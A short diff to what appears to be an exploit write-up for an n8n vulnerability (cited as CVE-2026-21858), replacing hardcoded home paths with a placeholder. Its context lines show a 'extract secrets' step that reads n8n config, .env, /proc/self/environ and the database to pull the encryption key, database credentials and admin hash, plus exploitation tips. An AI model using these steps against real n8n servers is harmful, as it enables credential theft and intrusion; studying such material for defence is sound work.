@@ -40,8 +40,8 @@ print(content)
 ### Step 2: Extract secrets
 ```python
 # Read n8n config
-for f in ['/home/n8n/.n8n/config', '/home/n8n/.n8n/.env',
-          '/proc/self/environ', '/home/n8n/.n8n/database.sqlite']:
+for f in ['<WORKDIR>/.n8n/config', '<WORKDIR>/.n8n/.env',
+          '/proc/self/environ', '<WORKDIR>/.n8n/database.sqlite']:
     # ... same file read technique
     pass
 # Extract: N8N_ENCRYPTION_KEY, DB credentials, admin password hash
@@ -72,5 +72,5 @@ requests.post(f'{TARGET}/rest/workflows',
 - Form Trigger must be active (workflow enabled with form node)
 - `formWaitingUrl` has a timeout — fetch quickly after POST
 - n8n runs as `n8n` user (uid 1000), not root
-- SQLite DB path varies: ~/.n8n/database.sqlite or /home/n8n/.n8n/
+- SQLite DB path varies: ~/.n8n/database.sqlite or <WORKDIR>/.n8n/
 - Source: EQSTLab/CVE-2026-21858
